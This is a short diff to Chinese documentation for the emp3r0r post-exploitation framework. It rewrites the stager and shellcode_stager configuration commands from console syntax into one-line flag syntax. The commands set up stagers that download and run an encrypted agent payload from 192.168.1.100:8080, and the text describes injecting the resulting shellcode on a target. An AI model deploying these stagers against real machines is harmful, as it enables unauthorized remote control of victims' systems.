@@ -41,14 +41,7 @@ stager 通过 emp3r0r 控制台中的 `stager` 模块进行配置。
 1.  **启动监听器**：用 emp3r0r 监听器提供加密的 agent payload（可以做反向代理，但 stager 无法从任意服务器下载）。
 2.  **配置 Stager**：
     ```bash
-    use stager
-    set DOWNLOAD_HOST 192.168.1.100
-    set DOWNLOAD_PORT 8080
-    set DOWNLOAD_PATH /agent.enc
-    set DOWNLOAD_KEY my_secret_key
-    set BUILD_EXE no
-    set ARCH amd64
-    run
+    stager --DOWNLOAD_HOST 192.168.1.100 --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH /agent.enc --DOWNLOAD_KEY my_secret_key --BUILD_EXE no --ARCH amd64
     ```
     同时生成匹配传输配置的 agent：
     ```bash
@@ -107,13 +100,7 @@ stager 通过 emp3r0r 控制台中的 `stager` 模块进行配置。
 1.  **启动监听器**：确保您的监听器正在运行并提供 payload 服务。
 2.  **配置 Stager**：
     ```bash
-    use shellcode_stager
-    set LISTENER_TYPE HTTP
-    set DOWNLOAD_HOST 192.168.1.100
-    set DOWNLOAD_PORT 8080
-    set DOWNLOAD_PATH /agent.enc
-    set DOWNLOAD_KEY my_secret_key
-    run
+    shellcode_stager --LISTENER_TYPE HTTP --DOWNLOAD_HOST 192.168.1.100 --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH /agent.enc --DOWNLOAD_KEY my_secret_key
     ```
 3.  **部署**：该模块将生成一个 shellcode payload，您可以将其注入或在目标上执行。
 
